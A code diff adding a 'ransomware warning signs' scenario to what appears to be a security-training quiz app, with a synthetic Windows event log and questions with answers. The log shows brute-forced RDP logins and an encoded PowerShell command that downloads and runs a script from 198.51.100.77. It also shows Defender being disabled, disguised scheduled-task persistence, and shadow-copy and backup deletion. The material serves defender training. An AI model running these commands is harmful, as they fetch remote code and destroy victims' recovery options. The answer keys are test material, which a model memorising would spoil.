@@ -49,6 +49,44 @@ export const SCENARIOS = [
   ]
  },
  {
+  "id": "ransomware",
+  "title": "Ransomware warning signs",
+  "level": "Intermediate",
+  "blurb": "A front desk PC is being prepared for ransomware. Find out how they got in and what they switched off.",
+  "text": "2026-12-21T07:52:10+00:00 FRONTDESK-PC EventID=4624 LogonType=2 TargetUserName=reception IpAddress=10.0.6.12\n2026-12-21T07:52:40+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=reception NewProcessName=\"C:\\Program Files\\Microsoft Office\\OUTLOOK.EXE\" CommandLine=\"OUTLOOK.EXE\"\n2026-12-21T08:10:05+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=reception NewProcessName=\"C:\\Program Files\\Google\\Chrome\\chrome.exe\" CommandLine=\"chrome.exe --profile-directory=Default\"\n2026-12-21T08:31:00+00:00 OFFICE-02 EventID=4624 LogonType=2 TargetUserName=k.olsen IpAddress=10.0.6.14\n2026-12-21T08:32:20+00:00 OFFICE-02 EventID=4688 SubjectUserName=k.olsen NewProcessName=\"C:\\Program Files\\Microsoft Office\\EXCEL.EXE\" CommandLine=\"EXCEL.EXE bookings.xlsx\"\n2026-12-21T09:00:00+00:00 OFFICE-02 EventID=4688 SubjectUserName=it.admin NewProcessName=\"C:\\Windows\\System32\\vssadmin.exe\" CommandLine=\"vssadmin list shadows\"\n2026-12-21T09:00:30+00:00 OFFICE-02 EventID=4688 SubjectUserName=it.admin NewProcessName=\"C:\\Windows\\System32\\schtasks.exe\" CommandLine=\"schtasks /query /tn NightlyBackup\"\n2026-12-21T12:41:00+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=admin IpAddress=203.0.113.170\n2026-12-21T12:41:09+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=administrator IpAddress=203.0.113.170\n2026-12-21T12:41:18+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=user IpAddress=203.0.113.170\n2026-12-21T12:41:27+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:41:36+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:41:45+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:42:00+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:42:09+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:42:18+00:00 FRONTDESK-PC EventID=4625 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:42:40+00:00 FRONTDESK-PC EventID=4624 LogonType=10 TargetUserName=frontdesk IpAddress=203.0.113.170\n2026-12-21T12:42:41+00:00 FRONTDESK-PC EventID=4672 SubjectUserName=frontdesk\n2026-12-21T12:44:05+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\whoami.exe\" CommandLine=\"whoami /priv\"\n2026-12-21T12:45:30+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" CommandLine=\"powershell -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcANwAvAHUAcABkAGEAdABlAC4AcABzADEAJwApAA==\"\n2026-12-21T12:46:12+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" CommandLine=\"powershell Set-MpPreference -DisableRealtimeMonitoring $true\"\n2026-12-21T12:46:20+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" CommandLine=\"powershell Add-MpPreference -ExclusionPath C:\\ProgramData\\upd\"\n2026-12-21T12:48:00+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\schtasks.exe\" CommandLine=\"schtasks /create /tn OneDriveSync /tr C:\\ProgramData\\upd\\svc.exe /sc onlogon /rl highest\"\n2026-12-21T12:50:15+00:00 OFFICE-02 EventID=4624 LogonType=2 TargetUserName=k.olsen IpAddress=10.0.6.14\n2026-12-21T12:53:30+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\vssadmin.exe\" CommandLine=\"vssadmin delete shadows /all /quiet\"\n2026-12-21T12:53:38+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\bcdedit.exe\" CommandLine=\"bcdedit /set {default} recoveryenabled no\"\n2026-12-21T12:53:45+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=frontdesk NewProcessName=\"C:\\Windows\\System32\\wbadmin.exe\" CommandLine=\"wbadmin delete catalog -quiet\"\n2026-12-21T13:05:00+00:00 FRONTDESK-PC EventID=4688 SubjectUserName=reception NewProcessName=\"C:\\Program Files\\Microsoft Office\\OUTLOOK.EXE\" CommandLine=\"OUTLOOK.EXE\"",
+  "questions": [
+   {
+    "q": "Which account did they get into?",
+    "a": "frontdesk"
+   },
+   {
+    "q": "What address did the hidden PowerShell command download from?",
+    "a": "198.51.100.77",
+    "also": [
+     "http://198.51.100.77/update.ps1",
+     "http://198.51.100.77",
+     "198.51.100.77/update.ps1"
+    ],
+    "why": "The command was encoded. Signal decodes it for you."
+   },
+   {
+    "q": "What name did they give the scheduled task?",
+    "a": "OneDriveSync",
+    "why": "It copies the name of a real program so it doesn't stand out."
+   },
+   {
+    "q": "Which program deleted the restore copies?",
+    "a": "vssadmin",
+    "also": [
+     "vssadmin.exe",
+     "vssadmin delete shadows",
+     "vssadmin delete shadows /all /quiet"
+    ],
+    "why": "On OFFICE-02 it only listed them, which is harmless."
+   }
+  ]
+ },
+ {
   "id": "webshell",
   "title": "Web shell on a store",
   "level": "Advanced",
